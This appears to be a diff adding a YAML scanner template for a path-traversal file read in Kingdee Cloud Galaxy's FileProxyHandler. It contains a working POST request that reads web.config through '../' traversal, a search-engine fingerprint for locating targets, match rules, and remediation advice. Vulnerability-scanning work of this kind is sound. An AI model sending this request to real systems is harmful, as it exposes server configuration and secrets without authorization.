@@ -1,0 +1,74 @@
+Id:
+VulnIde: 'vuln-Tss-0449-2'
+Name: '金蝶云星空管理中心-文件读取-FileProxyHandler'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/FileProxyHandler.kdfile'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      Ope=SDL&F=..%2F..%2Fweb.config&Area=0&Step=100000000
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      <configuration
+      <system.web
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】漏洞描述
+
+  金蝶云星空是金蝶软件推出的一款ERP云服务平台，主要为数字经济时代的中大及成长型企业提供服务。其产品模块包含供应链、智能制造、电商、阿米巴管理等，旨在帮助企业实现数字化营销新生态及管理重构。
+
+  网络测绘
+
+
+  app="金蝶云星空-管理中心"
+
+  漏洞POC
+
+
+  POST /FileProxyHandler.kdfile HTTP/1.1
+  Host: 地址
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/118.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 52
+  Connection: close
+  Upgrade-Insecure-Requests: 1
+
+  Ope=SDL&F=..%2F..%2Fweb.config&Area=0&Step=100000000
+
+  漏洞复现
+
+
+
+
+
+  使用bp发送数据包
+  【判定依据】响应体出现 `<configuration`、`<system.web`（IIS web.config 根元素）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-6204）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
